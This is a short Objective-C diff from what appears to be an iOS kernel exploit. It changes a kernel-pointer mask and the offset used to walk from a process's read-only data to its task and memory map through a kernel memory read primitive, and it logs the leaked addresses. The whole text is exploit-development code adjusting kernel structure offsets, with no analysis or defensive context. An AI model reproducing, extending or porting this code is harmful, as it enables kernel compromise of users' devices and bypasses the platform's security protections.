@@ -147,8 +147,8 @@ static uint64_t SocketPreflightPointer(uint64_t raw) {
 
 static BOOL IsSocketPreflightPointer(uint64_t value) {
     return value != 0 &&
-        (value & UINT64_C(0xffffff8000000000)) ==
-            UINT64_C(0xffffff8000000000);
+        (value & UINT64_C(0xffffffc000000000)) ==
+            UINT64_C(0xffffffc000000000);
 }
 
 // The exact kernel's process table hashes the app-controlled 32-bit PID.
@@ -4974,7 +4974,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                              @"process read-only data")) break;
             [self emit:[NSString stringWithFormat:
                 @"PT_DIAG procRO=%@", Hex64(procRO)]];
-            if (!readPointer(procRO + 0x8, &task, @"app task")) break;
+            if (!readPointer(procRO + 0x10, &task, @"app task")) break;
             [self emit:[NSString stringWithFormat:
                 @"PT_DIAG task=%@", Hex64(task)]];
             if (!readPointer(task + 0x28, &map, @"app map")) break;
